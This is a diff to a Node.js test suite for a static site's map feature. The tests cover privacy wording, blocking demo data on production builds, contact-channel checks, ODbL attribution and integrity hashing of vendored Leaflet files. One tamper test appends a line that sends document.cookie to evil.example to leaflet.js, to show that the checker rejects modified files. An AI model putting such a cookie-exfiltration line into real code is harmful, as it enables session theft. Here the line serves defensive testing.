@@ -4,7 +4,7 @@ import { test, after } from 'node:test';
 import assert from 'node:assert/strict';
 import { spawnSync } from 'node:child_process';
 import { createHash } from 'node:crypto';
-import { readFileSync, writeFileSync, existsSync, mkdtempSync, mkdirSync, cpSync, rmSync, readdirSync, statSync } from 'node:fs';
+import { readFileSync, writeFileSync, appendFileSync, existsSync, mkdtempSync, mkdirSync, cpSync, rmSync, readdirSync, statSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { dirname, join } from 'node:path';
 import { fileURLToPath } from 'node:url';
@@ -239,11 +239,11 @@ test('內容安全政策：img-src 只為設定檔的圖磚網域放寬；tiles 
   assert.match(mismatch.out, /img-src 必須正好是/);
 });
 
-test('底圖什麼時候會問：常駐短說明照實寫「定位才先問、其他方式直接載入」，而且和按鈕關聯；詳細說明與關於頁一致', () => {
+test('底圖什麼時候會問：常駐短說明照實寫「定位才先問、其他方式直接載入、勾選過之後定位也直接載入」，而且和按鈕關聯；詳細說明與關於頁一致', () => {
   for (const t of [fx, osm]) {
     const nearby = nearbyOf(read(t.dir, 'index.html'));
     const tiles = text((nearby.match(/<span id="n-privacy-tiles">([\s\S]*?)<\/span>/) || [])[1] || '');
-    assert.equal(tiles, '街道底圖來自 OpenStreetMap：用定位找附近時，第一次載入前會先問你；選地區、示範或點地圖時會直接載入。不想連過去，先取消勾選「載入街道底圖」。');
+    assert.equal(tiles, '街道底圖來自 OpenStreetMap：還沒選過時，定位後載入前會先問你；選地區、示範或點地圖時會直接載入。不想連過去，先取消勾選「載入街道底圖」。');
     // 規格 4.8 的行為：選地區、示範、點泡泡在還沒選過底圖時是直接載入。短說明不可以只寫「載入前會先問你」
     assert.ok(!text(nearby).includes('街道底圖來自 OpenStreetMap，載入前會先問你。'), '不可以對所有情況都承諾「載入前會先問你」');
     assert.ok(tiles.includes('載入前會先問你') && tiles.includes('直接載入') && tiles.includes('取消勾選「載入街道底圖」'));
@@ -255,10 +255,21 @@ test('底圖什麼時候會問：常駐短說明照實寫「定位才先問、�
     for (const id of ['n-privacy-loc', 'n-privacy-tiles']) assert.equal(nearby.split(`id="${id}"`).length - 1, 1, `${id} 只出現一次`);
     // 詳細說明與關於頁講的是同一件事
     const more = text(block(nearby, 'n-privacy-more', /<\/details>/));
-    assert.ok(more.includes('這次瀏覽用過定位找附近的話，第一次會先問你') && more.includes('會直接載入，這時地圖範圍和你的位置無關'));
+    assert.ok(more.includes('還沒選過要不要載入底圖時，這次瀏覽用過定位找附近的話會先問你') && more.includes('會直接載入，這時地圖範圍和你的位置無關'));
     const privacy = text(sectionOf(read(t.dir, 'about/index.html'), 'privacy'));
-    assert.ok(privacy.includes('這次瀏覽用過定位找附近的話，第一次會先問你；沒用過定位時（選地區、示範、點地圖上的數字或搜尋這個區域）會直接載入。'));
+    assert.ok(privacy.includes('還沒選過要不要載入底圖時，這次瀏覽用過定位找附近的話會先問你；'));
+    assert.ok(privacy.includes('沒用過定位時（選地區、示範、點地圖上的數字或搜尋這個區域）會直接載入。'));
     assert.ok(!privacy.includes('才可能載入；用定位找附近時會先問你。'));
+    // 查核發現（PH-1）：「定位時第一次會先問你」不可以寫成沒有條件的句子。只要親手勾過「載入街道底圖」（設定存成 on），
+    // 之後第一次定位就不會再問、以使用者位置為中心的圖磚請求直接送出。常駐短說明的「會先問你」要帶條件（還沒選過時）；
+    // 勾選框旁的說明、詳細說明與關於頁要寫出「勾選過之後定位也直接載入，範圍以你的位置為中心」
+    const note = text((nearby.match(/<p[^>]* id="n-tiles-note">([\s\S]*?)<\/p>/) || [])[1] || '');
+    assert.equal(note, '勾選時，OpenStreetMap 的伺服器會收到你的 IP 位址，以及你正在看的地圖範圍。勾選之後，用定位找附近也會直接載入，範圍以你的位置為中心。');
+    assert.ok(tiles.includes('還沒選過時，定位後載入前會先問你') && !tiles.includes('第一次載入前會先問你'), '常駐短說明的「會先問你」要帶條件');
+    for (const [where, t2] of [['詳細說明', more], ['關於頁', privacy]]) {
+      assert.ok(t2.includes('勾選過「載入街道底圖」') && t2.includes('用定位找附近也會直接載入，範圍以你的位置為中心'), `${where}要寫出勾選過之後定位也直接載入`);
+      assert.ok(!t2.includes('這次瀏覽用過定位找附近的話，第一次會先問你'), `${where}不可以留著沒有條件的「第一次會先問你」`);
+    }
   }
   // 沒有設定圖磚：沒有底圖那一段，示範鈕也就沒有要關聯的說明；定位鈕的關聯照舊
   const t = build({ GEO_DIR: FIXTURE, MAP_CONFIG: configFile({ ...mapConfig(), tiles: null }) });
@@ -526,13 +537,120 @@ test('repo 裡的種子地名表：格式正確、座標在台灣、含台北車
   assert.deepEqual(validateAreas(fixtureAreas), []);
 });
 
-test('示範資料不能上正式站：指定正式網址時建置可以完成，但 check-dist 失敗', () => {
+// 查核發現（SEC-2）：原本這種情況建置照常輸出地圖、再由 check-dist 擋下，等於正式站的整條建置失敗（每日重建與之後的部署都被擋）。
+// 壞掉的 data/geo 不可以讓正式建置失敗：改成建置時就不輸出地圖並警告；check-dist 的那一條留著當最後防線。
+test('示範資料不能上正式站：指定正式網址時建置不輸出地圖（警告，其餘照常，check-dist 通過）；嚴格模式才中止；check-dist 仍是最後防線', () => {
   const t = build({ GEO_DIR: FIXTURE, SITE_URL: 'https://example.com' });
   assert.equal(t.status, 0, t.out);
-  assert.ok(read(t.dir, 'index.html').includes('id="nearby"'));
+  assert.match(t.out, /示範資料不上正式站，沒有輸出地圖/);
+  assert.match(t.out, /沒有輸出地圖：示範資料不上正式站/);
+  assert.ok(!read(t.dir, 'index.html').includes('id="nearby"') && !existsSync(join(t.dir, 'data/geo')) && !existsSync(join(t.dir, 'assets/vendor/leaflet')));
+  assert.ok(existsSync(join(t.dir, 'cards/index.html')) && existsSync(join(t.dir, 'me/index.html')), '其餘頁面照常建置');
   const chk = run('scripts/check-dist.mjs', [t.name], { SITE_URL: 'https://example.com' });
+  assert.equal(chk.status, 0, chk.out);
+  // 代管平台讀到的正式網域也算正式網址（Vercel 的每日重建走的是這一條）
+  const v = build({ GEO_DIR: FIXTURE, VERCEL: '1', VERCEL_PROJECT_PRODUCTION_URL: 'example.vercel.app', REPO_URL: 'https://github.com/example/repo' });
+  assert.equal(v.status, 0, v.out);
+  assert.ok(!read(v.dir, 'index.html').includes('id="nearby"'));
+  assert.equal(run('scripts/check-dist.mjs', [v.name], { VERCEL: '1', VERCEL_PROJECT_PRODUCTION_URL: 'example.vercel.app' }).status, 0);
+  // 嚴格模式：直接中止
+  const strict = build({ GEO_DIR: FIXTURE, SITE_URL: 'https://example.com', GEO_STRICT: '1' });
+  assert.notEqual(strict.status, 0);
+  assert.match(strict.out, /示範用的虛構店點（fixture），不能用正式網址建置，已中止建置（GEO_STRICT=1）/);
+  // 最後防線：示範資料的產出（預設網址建出來的）拿去用正式網址檢查，check-dist 不放行
+  const last = run('scripts/check-dist.mjs', [fx.name], { SITE_URL: 'https://shengqian-luopan.vercel.app' });
+  assert.equal(last.status, 1);
+  assert.match(last.out, /示範用的虛構店點（fixture），不能用正式網址建置上線/);
+});
+
+// 查核發現（SEC-1）：check-dist 原本只看 Leaflet 的檔案在不在；產出資料夾裡的 leaflet.js 被改過、或同時改掉程式與 VERSION.json 的提交都過得了。
+test('check-dist 重算 Leaflet 各檔的雜湊（寫死的已知值，不讀 VERSION.json）：被改過、少一個、多一個檔都不放行', () => {
+  const src = readFileSync(join(root, 'scripts/check-dist.mjs'), 'utf8');
+  assert.ok(!src.includes('VERSION.json\'') && !/readFileSync\([^)]*VERSION\.json/.test(src), 'check-dist 不可以從 VERSION.json 讀期望值');
+  const known = JSON.parse(readFileSync(join(root, 'src/vendor/leaflet/VERSION.json'), 'utf8')).sha256;
+  for (const [f, h] of Object.entries(known)) assert.ok(src.includes(`'${h}'`), `check-dist 要寫死 ${f} 的雜湊`);
+  const copy = (mutate) => {
+    const name = `dist-test-geo-${process.pid}-tamper-${seq++}`;
+    const dir = join(root, name);
+    made.push(dir);
+    cpSync(osm.dir, dir, { recursive: true });
+    mutate(join(dir, 'assets/vendor/leaflet'));
+    return run('scripts/check-dist.mjs', [name]);
+  };
+  assert.equal(copy(() => {}).status, 0, '原封不動的複本要通過');
+  const js = copy((d) => appendFileSync(join(d, 'leaflet.js'), '\n;fetch("https://evil.example/?"+document.cookie);\n'));
+  assert.equal(js.status, 1);
+  assert.match(js.out, /assets\/vendor\/leaflet\/leaflet\.js 的內容和 Leaflet 1\.9\.4 官方發行檔不符/);
+  const css = copy((d) => appendFileSync(join(d, 'leaflet.css'), '\n.x{background:url(https://evil.example/a.png)}\n'));
+  assert.equal(css.status, 1);
+  assert.match(css.out, /leaflet\.css 的內容和 Leaflet 1\.9\.4 官方發行檔不符/);
+  const img = copy((d) => writeFileSync(join(d, 'images/marker-icon.png'), 'not the image'));
+  assert.equal(img.status, 1);
+  assert.match(img.out, /images\/marker-icon\.png 的內容和 Leaflet 1\.9\.4 官方發行檔不符/);
+  const gone = copy((d) => rmSync(join(d, 'images/layers.png')));
+  assert.equal(gone.status, 1);
+  assert.match(gone.out, /缺少 assets\/vendor\/leaflet\/images\/layers\.png/);
+  const extra = copy((d) => writeFileSync(join(d, 'extra.js'), 'alert(1)'));
+  assert.equal(extra.status, 1);
+  assert.match(extra.out, /assets\/vendor\/leaflet\/ 多了清單以外的檔案：extra\.js/);
+});
+
+// 查核發現（RP-3）：「正式站沒有聯絡管道就不輸出地圖」原本只看網址是不是預設值；在 Vercel 上讀不到正式網域時網址會退回預設值，
+// 於是真實店點的地圖與定位照常輸出，關於頁卻寫「本站目前沒有設定聯絡管道」。
+test('聯絡管道：在代管平台上建置（VERCEL、CF_PAGES）即使讀不到正式網域，沒有聯絡管道也不輸出地圖；CI 不算；check-dist 另外擋一次', () => {
+  for (const env of [{ VERCEL: '1', CI: '1', VERCEL_ENV: 'production' }, { CF_PAGES: '1' }]) {
+    const no = build({ GEO_DIR: OSM_DIR, ...env });
+    assert.equal(no.status, 0, no.out);
+    assert.match(no.out, /沒有設定聯絡管道，這次建置不輸出地圖/);
+    assert.ok(!read(no.dir, 'index.html').includes('id="nearby"') && !existsSync(join(no.dir, 'data/geo')), JSON.stringify(env));
+    assert.equal(run('scripts/check-dist.mjs', [no.name], env).status, 0);
+    const yes = build({ GEO_DIR: OSM_DIR, ...env, REPO_URL: 'https://github.com/example/repo' });
+    assert.equal(yes.status, 0, yes.out);
+    assert.ok(read(yes.dir, 'index.html').includes('id="nearby"'), '有聯絡管道就照常輸出');
+    assert.equal(run('scripts/check-dist.mjs', [yes.name], env).status, 0);
+  }
+  // CI（ci.yml 的建置沒有聯絡管道）仍然輸出地圖
+  const ci = build({ GEO_DIR: OSM_DIR, CI: '1', GITHUB_ACTIONS: 'true', GEO_STRICT: '1' });
+  assert.equal(ci.status, 0, ci.out);
+  assert.ok(read(ci.dir, 'index.html').includes('id="nearby"'));
+  // check-dist：沒有聯絡管道的產出（本機或 CI 建的）拿到代管平台的環境檢查，不放行
+  assert.match(read(osm.dir, 'index.html').match(/<section[^>]*id="nearby"[^>]*>/)[0], /data-contact=""/);
+  const chk = run('scripts/check-dist.mjs', [osm.name], { VERCEL: '1' });
   assert.equal(chk.status, 1);
-  assert.match(chk.out, /示範用的虛構店點（fixture），不能用正式網址建置上線/);
+  assert.match(chk.out, /首頁有「附近的實體通路」但沒有聯絡管道/);
+  assert.equal(run('scripts/check-dist.mjs', [osm.name]).status, 0, '不在代管平台上時不擋');
+});
+
+// 查核發現（PH-4）：對外提供的地名檔是 OpenStreetMap 的衍生資料，但檔案本身沒有授權與出處欄位，關於頁也沒提到「選地區」的地名表。
+test('地名表的授權：管線產生的地名表（src 是 osm）輸出時帶授權與出處，關於頁提到地名；種子與示範資料不掛', () => {
+  const dir = tmp('luopan-geo-areas-osm-');
+  cpSync(OSM_DIR, dir, { recursive: true });
+  const areas = JSON.parse(readFileSync(join(dir, 'areas.json'), 'utf8'));
+  writeFileSync(join(dir, 'areas.json'), JSON.stringify({ ...areas, src: 'osm' }));
+  const t = build({ GEO_DIR: dir });
+  assert.equal(t.status, 0, t.out);
+  const out = json(t.dir, 'data/geo/areas.json');
+  const idx = json(t.dir, 'data/geo/index.json');
+  assert.deepEqual(Object.keys(out), ['v', 'src', 'license', 'licenseUrl', 'attribution', 'source', 'areas']);
+  assert.deepEqual([out.src, out.license, out.licenseUrl, out.attribution, out.source], ['osm', 'ODbL-1.0', 'https://opendatacommons.org/licenses/odbl/1-0/', '© OpenStreetMap contributors', 'https://www.openstreetmap.org/copyright']);
+  assert.deepEqual([out.license, out.licenseUrl, out.attribution, out.source], [idx.license, idx.licenseUrl, idx.attribution, idx.source], '和索引檔相同');
+  assert.equal(out.areas.length, areas.areas.length);
+  const about = text(read(t.dir, 'about/index.html'));
+  assert.ok(about.includes('實體門市的位置與「選地區」的鄉鎮市區地名來自 OpenStreetMap') && about.includes('店點資料與地名表同樣依 ODbL 提供') && about.includes('同資料夾的 areas.json'));
+  assert.equal(run('scripts/check-dist.mjs', [t.name]).status, 0);
+  // 種子（本站自編）：不掛 OpenStreetMap 的授權，關於頁也不說地名來自 OpenStreetMap
+  const seed = json(osm.dir, 'data/geo/areas.json');
+  assert.deepEqual(Object.keys(seed), ['v', 'src', 'areas']);
+  assert.equal(seed.src, 'seed');
+  const aboutSeed = text(read(osm.dir, 'about/index.html'));
+  assert.ok(aboutSeed.includes('實體門市的位置來自 OpenStreetMap') && !aboutSeed.includes('鄉鎮市區地名來自'));
+  // 示範資料：就算地名表寫的是 osm 也不掛
+  const fdir = tmp('luopan-geo-areas-fx-');
+  cpSync(join(root, FIXTURE), fdir, { recursive: true });
+  writeFileSync(join(fdir, 'areas.json'), JSON.stringify({ ...areas, src: 'osm' }));
+  const f = build({ GEO_DIR: fdir });
+  assert.equal(f.status, 0, f.out);
+  assert.deepEqual(Object.keys(json(f.dir, 'data/geo/areas.json')), ['v', 'src', 'areas']);
 });
 
 test('聯絡管道：正式站沒有聯絡管道就不輸出地圖；設定後關於頁有連結；格式不對中止建置', () => {
